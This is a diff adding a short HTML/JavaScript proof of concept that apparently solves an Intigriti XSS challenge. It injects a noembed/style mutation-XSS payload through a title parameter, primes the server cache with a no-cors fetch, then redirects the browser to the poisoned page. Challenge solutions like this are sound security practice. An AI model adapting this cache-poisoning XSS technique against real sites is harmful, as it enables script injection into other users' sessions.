@@ -1,0 +1,16 @@
+<script>
+//  const HOST = "http://localhost:8000";
+  const HOST = "https://challenge-1224.intigriti.io";
+
+  const payload = `ENDCI   ><noembed><p id='</noembed><style/onload=alert(origin)>'>`;
+  const url = HOST + "/index.php/view?" + new URLSearchParams({ title: payload, cb: Math.random() });
+
+  (async () => {
+    // Cache it on the server-side, not client-side
+    await fetch(url, {
+      mode: "no-cors",
+    });
+    // Then visit the page
+    location = url;
+  })();
+</script>
